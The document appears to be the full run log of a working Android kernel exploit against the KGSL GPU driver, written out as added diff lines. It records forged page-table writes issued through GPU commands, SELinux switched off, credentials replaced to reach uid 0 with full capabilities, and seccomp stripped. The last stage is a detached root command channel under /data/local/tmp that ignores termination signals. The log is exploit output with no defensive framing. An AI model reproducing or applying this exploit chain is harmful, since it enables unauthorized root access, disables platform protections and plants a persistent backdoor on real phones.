+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0xa6a32fd3 -> gpuaddr 0x00000000b0400098 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400098 00000000 a6a32fd3 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=40 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[V9] walk[0] task=0xffffffc466a31c00 pid@0x5f8=7523 tgid=7523 comm@0x7c0="kgsl_v15" (legacy pid@0x5f0=0)
+[V9] FOUND self: task=0xffffffc466a31c00 pid=7523 comm="kgsl_v15" (after 0 backward step(s))
+[V9] task->mm(0x550)=0xffffffc4b2a5e4c0 ; real_cred(0x7b0)=0xffffffc4ace51c00 ; cred(0x7b8)=0xffffffc4ace51c00
+[gw64] kmap: 0x01e80001f2a5efd3 -> gpuaddr 0x00000000b04000a0 (high 0x01e80001 first, then low 0xf2a5efd3)
+[gw32] CP_MEM_WRITE 0x01e80001 -> gpuaddr 0x00000000b04000a4 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000a4 00000000 01e80001 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=41 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0xf2a5efd3 -> gpuaddr 0x00000000b04000a0 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000a0 00000000 f2a5efd3 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=42 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[V9] mm->pgd(0x40)=0xffffffc40f0b5000
+[gw64] kmap: 0x01e8000082777fd3 -> gpuaddr 0x00000000b04000a8 (high 0x01e80000 first, then low 0x82777fd3)
+[gw32] CP_MEM_WRITE 0x01e80000 -> gpuaddr 0x00000000b04000ac (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000ac 00000000 01e80000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=43 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x82777fd3 -> gpuaddr 0x00000000b04000a8 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000a8 00000000 82777fd3 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=44 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[V10] selinux_enforcing @0xffffff9238b778cc = 1 (before) ; /sys/fs/selinux/enforce -> -1
+[gw64] kmap: 0x01e8000082777f53 -> gpuaddr 0x00000000b04000b0 (high 0x01e80000 first, then low 0x82777f53)
+[gw32] CP_MEM_WRITE 0x01e80000 -> gpuaddr 0x00000000b04000b4 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000b4 00000000 01e80000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=45 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x82777f53 -> gpuaddr 0x00000000b04000b0 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000b0 00000000 82777f53 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=46 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[V10] selinux_enforcing readback = 0 ; /sys/fs/selinux/enforce -> 0
+[V11] before: getuid()=10212 geteuid()=10212 ; init_cred+slide=0xffffff9238820b28
+[gw64] kmap: 0x01e80001a6a32f53 -> gpuaddr 0x00000000b04000b8 (high 0x01e80001 first, then low 0xa6a32f53)
+[gw32] CP_MEM_WRITE 0x01e80001 -> gpuaddr 0x00000000b04000bc (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000bc 00000000 01e80001 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=47 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0xa6a32f53 -> gpuaddr 0x00000000b04000b8 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000b8 00000000 a6a32f53 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=48 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[V11] task->cred=0xffffff9238820b28 ; task->real_cred=0xffffff9238820b28 (expect 0xffffff9238820b28)
+[V11] after: getuid()=0 geteuid()=0 -> UID 0 OK
+[V11] status: Uid:	0	0	0	0
+[V11] status: Gid:	0	0	0	0
+[V11] status: CapInh:	0000000000000000
+[V11] status: CapPrm:	0000003fffffffff
+[V11] status: CapEff:	0000003fffffffff
+[V11] status: CapBnd:	0000003fffffffff
+[V11] status: Seccomp:	2
+[gw64] kmap: 0x01e80001a6a31fd3 -> gpuaddr 0x00000000b04000c0 (high 0x01e80001 first, then low 0xa6a31fd3)
+[gw32] CP_MEM_WRITE 0x01e80001 -> gpuaddr 0x00000000b04000c4 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000c4 00000000 01e80001 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=49 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0xa6a31fd3 -> gpuaddr 0x00000000b04000c0 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000c0 00000000 a6a31fd3 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=50 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[V15] task=0xffffffc466a31c00 : thread_info.flags=0x0000000000000800 (TIF_SECCOMP(bit11)=1) ; seccomp@+0x850 mode=2 filter=0xffffffc393eec300
+[gw64] kmap: 0x01e80001a6a31f53 -> gpuaddr 0x00000000b04000c8 (high 0x01e80001 first, then low 0xa6a31f53)
+[gw32] CP_MEM_WRITE 0x01e80001 -> gpuaddr 0x00000000b04000cc (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000cc 00000000 01e80001 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=51 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0xa6a31f53 -> gpuaddr 0x00000000b04000c8 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000c8 00000000 a6a31f53 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=52 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[V15] after TIF clear: flags=0x0000000000000000 (TIF=0)
+[V15] after: mode=0 filter=0x0000000000000000
+[V15] /proc/self/status: Seccomp:	0
+[V15] mount(tmpfs) test: rc=0 errno=0 (Success)
+[V15] v15_ok=1 (seccomp mode after=0)
+
+[V12] disarming 15 forged PTE slot(s) (gw64 -> 0, high-then-low)...
+[gw64] disarm: 0x0000000000000000 -> gpuaddr 0x00000000b04000c8 (high 0x00000000 first, then low 0x00000000)
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b04000cc (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000cc 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=53 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b04000c8 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000c8 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=54 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw64] disarm: 0x0000000000000000 -> gpuaddr 0x00000000b04000c0 (high 0x00000000 first, then low 0x00000000)
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b04000c4 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000c4 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=55 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b04000c0 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000c0 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=56 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw64] disarm: 0x0000000000000000 -> gpuaddr 0x00000000b04000b8 (high 0x00000000 first, then low 0x00000000)
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b04000bc (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000bc 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=57 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b04000b8 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000b8 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=58 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw64] disarm: 0x0000000000000000 -> gpuaddr 0x00000000b04000b0 (high 0x00000000 first, then low 0x00000000)
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b04000b4 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000b4 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=59 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b04000b0 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000b0 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=60 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw64] disarm: 0x0000000000000000 -> gpuaddr 0x00000000b04000a8 (high 0x00000000 first, then low 0x00000000)
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b04000ac (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000ac 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=61 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b04000a8 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000a8 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=62 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw64] disarm: 0x0000000000000000 -> gpuaddr 0x00000000b04000a0 (high 0x00000000 first, then low 0x00000000)
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b04000a4 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000a4 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=63 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b04000a0 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b04000a0 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=64 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw64] disarm: 0x0000000000000000 -> gpuaddr 0x00000000b0400098 (high 0x00000000 first, then low 0x00000000)
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b040009c (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b040009c 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=65 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b0400098 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400098 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=66 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw64] disarm: 0x0000000000000000 -> gpuaddr 0x00000000b0400090 (high 0x00000000 first, then low 0x00000000)
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b0400094 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400094 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=67 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b0400090 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400090 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=68 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw64] disarm: 0x0000000000000000 -> gpuaddr 0x00000000b0400088 (high 0x00000000 first, then low 0x00000000)
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b040008c (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b040008c 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=69 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b0400088 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400088 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=70 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw64] disarm: 0x0000000000000000 -> gpuaddr 0x00000000b0400078 (high 0x00000000 first, then low 0x00000000)
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b040007c (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b040007c 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=71 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b0400078 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400078 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=72 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw64] disarm: 0x0000000000000000 -> gpuaddr 0x00000000b0400070 (high 0x00000000 first, then low 0x00000000)
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b0400074 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400074 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=73 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b0400070 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400070 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=74 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw64] disarm: 0x0000000000000000 -> gpuaddr 0x00000000b0400068 (high 0x00000000 first, then low 0x00000000)
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b040006c (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b040006c 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=75 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b0400068 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400068 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=76 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw64] disarm: 0x0000000000000000 -> gpuaddr 0x00000000b0400060 (high 0x00000000 first, then low 0x00000000)
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b0400064 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400064 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=77 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b0400060 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400060 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=78 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw64] disarm: 0x0000000000000000 -> gpuaddr 0x00000000b0400058 (high 0x00000000 first, then low 0x00000000)
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b040005c (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b040005c 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=79 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b0400058 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400058 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=80 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw64] disarm: 0x0000000000000000 -> gpuaddr 0x00000000b0400050 (high 0x00000000 first, then low 0x00000000)
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b0400054 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400054 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=81 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b0400050 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400050 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=82 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[V12] disarmed 15 slot(s); mincore sample: still-present slots=0 (expect 0). Parking, NOT exiting.
+
+V9 VERDICT: GO (attempt 4)
+  V9 GO = V5 GO + V7/V8 oracle + V9 taskwalk + V10 selinux + V11 cred + V12 disarm/park:
+  V5: trigger OK (gpuaddr=0x00000000b0000000 tracked, Gorph=0x00000000b0400000, v1 magic) + destroyed=1 + candidates=370 (strict=370)
+      proof: owner region=245 (rb=0x6ea00000), candidate page=0, e0=0x00e800010c874f53, e8=0x016000008273bfd3; flipped_regions=1 restore_ok=1
+  V7: pa_zero=0x8273b000 kimage_voffset=0xffffff91b6400000 pa_text=0x80080000 (_text16 MATCH, kv_var MATCH)
+  V14: slide=0x000000122e400000 (auto or --slide)
+  V8: memstart=0xfffffffd40000000 align=1 init_task_ok=1 tasks.next=0xffffffc4b6688500 dm_match=1 lin_ok=1
+  V9: self task=0xffffffc466a31c00 pid=7523 (walk_steps=0 fallback=0) ; mm=0xffffffc4b2a5e4c0 pgd=0xffffffc40f0b5000
+      real_cred/cred before = 0xffffffc4ace51c00 / 0xffffffc4ace51c00
+  V10: selinux_enforcing 1 -> 0 ; /sys/fs/selinux/enforce -1 -> 0
+  V11: uid 10212 -> 0 (euid 0) ; CapEff/Uid printed from /proc/self/status above
+  V15: seccomp mode 2 -> 0 (TIF_SECCOMP+filter cleared) ; mount() test v15_ok=1
+  V12: disarmed 15 forged PTE slot(s) (gw64 -> 0), mincore sample clean
+  V13: usable-root stage (after V12 disarm) -> writes /data/local/tmp/kgsl_root_proof.txt (0600 root:root)
+       then root command channel: echo 'id' > /data/local/tmp/root_cmd ; cat /data/local/tmp/root_out
+       log: /data/local/tmp/kgsl_root_log.txt ; worker stays in the channel loop (no exit)
+  STATE RETAINED: spray VMAs, fd, ctx, cmd/mark/scratch, orphan Gorph mapping (forged slots zeroed).
+  [park] channel loop ignores SIGTERM/SIGINT/SIGHUP/SIGPIPE/SIGQUIT/SIGALRM, detached (setsid), stdio -> /dev/null.
+  [park] stop with: kill -9 7523
+
+[main] attempt 4: worker pid 7523 reported V9 GO (V12 disarmed, parked).
+[main]   trigger: tracked=0x00000000b0000000 orphan(Gorph)=0x00000000b0400000 XP=0xb0000000 XC=0xb0400000 PRE=0xb2000000
+[main]   V4: destroyed=1 candidates=370 (strict=370) nreg=512
+[main]   V5 proof: owner_region=245 owner_page=0 e0=0x00e800010c874f53 e8=0x016000008273bfd3 flipped_regions=1
+[main]            proof_tried=1 (p[9] writes) sig_mismatch=0 restore_ok=1
+[main]   V7 oracle: pa_zero=0x8273b000 kimage_voffset=0xffffff91b6400000 pa_text=0x80080000 text16=MATCH kv_var=MATCH
+[main]   V14 slide=0x000000122e400000
+[main]   V8 physvirt: memstart=0xfffffffd40000000 align=1 init_task_ok=1 tasks.next=0xffffffc4b6688500 dm_match=1 lin_ok=1
+[main]   V9 taskwalk: self_task=0xffffffc466a31c00 self_pid=7523 walk_steps=0 fallback=0 mm=0xffffffc4b2a5e4c0 pgd=0xffffffc40f0b5000
+[main]   V10 selinux: selinux_enforcing 1 -> 0 ; /sys/fs/selinux/enforce -1 -> 0
+[main]   V11 cred: uid 10212 -> 0 euid 0 ; V12 disarmed slots=15
+[main]   V15 seccomp: mode 2 -> 0 mount_ok=1
+[main]   classify: zero=139 RW-pte=370 RO-special=0 table=1 other=2
